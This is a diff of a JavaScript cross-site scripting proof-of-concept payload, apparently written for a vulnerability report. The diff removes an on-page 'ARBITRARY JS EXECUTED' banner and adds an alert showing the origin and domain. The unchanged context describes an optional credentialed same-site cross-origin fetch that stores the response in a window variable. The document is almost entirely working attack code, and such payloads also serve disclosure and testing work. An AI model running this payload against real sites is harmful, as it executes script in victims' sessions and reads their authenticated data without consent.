@@ -14,21 +14,6 @@
   };
   document.title = "XSS on " + location.origin;
 
-  function banner(text) {
-    var d = document.getElementById("cld-xss-marker");
-    if (!d) {
-      d = document.createElement("div");
-      d.id = "cld-xss-marker";
-      d.style.cssText =
-        "position:fixed;z-index:2147483647;top:0;left:0;right:0;" +
-        "background:#b00020;color:#fff;padding:12px;font:14px monospace";
-      document.body.appendChild(d);
-    }
-    d.textContent = text;
-  }
-
-  banner("ARBITRARY JS EXECUTED on " + location.origin);
-
   /*
    * Optional second half: credentialed, same-site cross-origin read.
    * Adjust the path to match the exact request proven in the report.
@@ -44,12 +29,10 @@
     })
     .then(function (res) {
       window.__CLD_CONSOLE__ = res;
-      banner(
-        "ARBITRARY JS EXECUTED on " + location.origin +
-        " | console HTTP " + res.status
-      );
     })
     .catch(function (e) {
       window.__CLD_CONSOLE_ERROR__ = String(e);
     });
+
+  alert("XSS on " + location.origin + "\n" + document.domain);
 })();
